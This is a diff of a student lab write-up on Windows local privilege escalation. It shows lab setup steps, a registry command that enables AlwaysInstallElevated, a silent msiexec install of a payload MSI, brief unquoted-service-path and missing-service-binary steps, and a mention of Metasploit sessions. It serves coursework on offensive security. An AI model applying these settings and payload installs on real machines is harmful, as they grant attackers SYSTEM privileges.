@@ -31,11 +31,16 @@
 
 * Download the winlocalpriv_escalation.zip file from Canvas. Password for the archive is: 
 password
-* Unzip the file and open an elevated Powershell prompt, change to the directory of the unzipped file.
+* Unzip the file and open an elevated PowerShell prompt, change to the directory of the unzipped file.
 * Run:
-`
+```
 .\Setup-Lab.ps1 -BenignServicePath “./benign-service/benign-service.exe” -ExploitPayloadPath "exploit-payload/exploit-payload.exe" -LabUser "champuser"
-`
+```
+The MSI installer did not elevate in sessions to system privileges, this was due to a script error and can be fixed by running the below code in an elevated PowerShell prompt
+```
+reg add "HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer" /v AlwaysInstallElevated /t REG_DWORD /d 1 /f
+```
+The issue itself was AlwaysInstallElevated requires matching registry entries in both HKLM and HKCU. The setup script placed the HKCU configuration in a startup script that wouldn't apply to the current active session.
 
 
 ### Task 2: Tech Journal Deliverables 
@@ -102,7 +107,15 @@ Trigger the msi installer:
 Start-Process -FilePath "msiexec.exe" -ArgumentList "/quiet /qn /i C:\Users\champuser\downloads\payload_installer.msi" -NoNewWindow -Wait
 ```
 
-Exploit 2: 
+Exploit 2: Unquoted Service Path 
+
+
+
+Exploit 3: Missing Service Binary
+
+Place missing.exe binary in C:\Program Files\Missing App\missing.exe
+
+Start Service with net start MissingBinSvc
 
 
 In order to see msf sessions and get into a shell, use:
